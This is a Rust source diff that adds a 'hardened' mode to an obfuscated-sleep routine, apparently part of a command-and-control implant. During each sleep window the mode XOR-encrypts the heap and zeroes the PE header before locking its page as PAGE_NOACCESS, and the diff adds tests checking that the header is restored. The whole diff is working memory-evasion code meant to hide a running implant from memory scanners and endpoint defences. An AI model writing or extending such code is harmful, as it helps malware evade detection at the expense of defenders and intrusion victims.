@@ -88,6 +88,11 @@ pub const SLEEP_TECHNIQUE_CRONOS: u32 = 1;
 /// On non-Windows builds falls back to a plain Tokio sleep.
 pub const SLEEP_TECHNIQUE_HEAP_ENC: u32 = 2;
 
+/// Technique identifier: hardened Cronos. Heap encryption when the process is
+/// single-threaded, and the PE header page is switched to `PAGE_NOACCESS`
+/// after zeroing for the duration of the sleep window.
+pub const SLEEP_TECHNIQUE_HARDENED: u32 = 3;
+
 /// Perform an optionally obfuscated sleep.
 ///
 /// When `technique` is [`SLEEP_TECHNIQUE_CRONOS`] on Windows, timer-queue
@@ -106,9 +111,14 @@ pub async fn obfuscated_sleep(duration_ms: u64, technique: u32) {
     }
 
     #[cfg(windows)]
-    if technique == SLEEP_TECHNIQUE_CRONOS || technique == SLEEP_TECHNIQUE_HEAP_ENC {
+    if technique == SLEEP_TECHNIQUE_CRONOS
+        || technique == SLEEP_TECHNIQUE_HEAP_ENC
+        || technique == SLEEP_TECHNIQUE_HARDENED
+    {
         use tracing::warn;
-        let heap_enc = technique == SLEEP_TECHNIQUE_HEAP_ENC;
+        let heap_enc =
+            technique == SLEEP_TECHNIQUE_HEAP_ENC || technique == SLEEP_TECHNIQUE_HARDENED;
+        let harden_headers = technique == SLEEP_TECHNIQUE_HARDENED;
 
         // Guard: heap encryption XOR-scrambles every live heap allocation for
         // the duration of the sleep window.  That is only safe when no other
@@ -135,7 +145,10 @@ pub async fn obfuscated_sleep(duration_ms: u64, technique: u32) {
             heap_enc
         };
 
-        match tokio::task::spawn_blocking(move || cronos::cronos_sleep(duration_ms, heap_enc)).await
+        match tokio::task::spawn_blocking(move || {
+            cronos::cronos_sleep(duration_ms, heap_enc, harden_headers)
+        })
+        .await
         {
             Ok(Ok(())) => return,
             Ok(Err(e)) => {
@@ -200,6 +213,7 @@ mod tests {
         assert_ne!(SLEEP_TECHNIQUE_NONE, SLEEP_TECHNIQUE_CRONOS);
         assert_ne!(SLEEP_TECHNIQUE_NONE, SLEEP_TECHNIQUE_HEAP_ENC);
         assert_ne!(SLEEP_TECHNIQUE_CRONOS, SLEEP_TECHNIQUE_HEAP_ENC);
+        assert_ne!(SLEEP_TECHNIQUE_HARDENED, SLEEP_TECHNIQUE_HEAP_ENC);
     }
 
     /// On non-Windows, [`SLEEP_TECHNIQUE_HEAP_ENC`] must fall back to plain
@@ -246,6 +260,29 @@ mod tests {
 
         assert_eq!(magic_before, magic_after, "PE MZ magic was not restored after HeapEnc sleep");
         assert_eq!(magic_after, [b'M', b'Z'], "MZ magic does not match expected value");
+    }
+
+    /// hardened 模式：睡眠期 PE 头页被锁成 NOACCESS，结束后必须恢复原样。
+    #[cfg(windows)]
+    #[tokio::test]
+    async fn hardened_sleep_restores_pe_header_magic() {
+        use windows_sys::Win32::System::LibraryLoader::GetModuleHandleW;
+
+        #[allow(unsafe_code)]
+        let magic_before = unsafe {
+            let base = GetModuleHandleW(std::ptr::null()) as *const u8;
+            [*base, *base.add(1)]
+        };
+
+        obfuscated_sleep(50, SLEEP_TECHNIQUE_HARDENED).await;
+
+        #[allow(unsafe_code)]
+        let magic_after = unsafe {
+            let base = GetModuleHandleW(std::ptr::null()) as *const u8;
+            [*base, *base.add(1)]
+        };
+
+        assert_eq!(magic_before, magic_after, "hardened sleep must restore the PE header");
     }
 
     /// On non-Windows, [`SLEEP_TECHNIQUE_CRONOS`] must fall back to plain
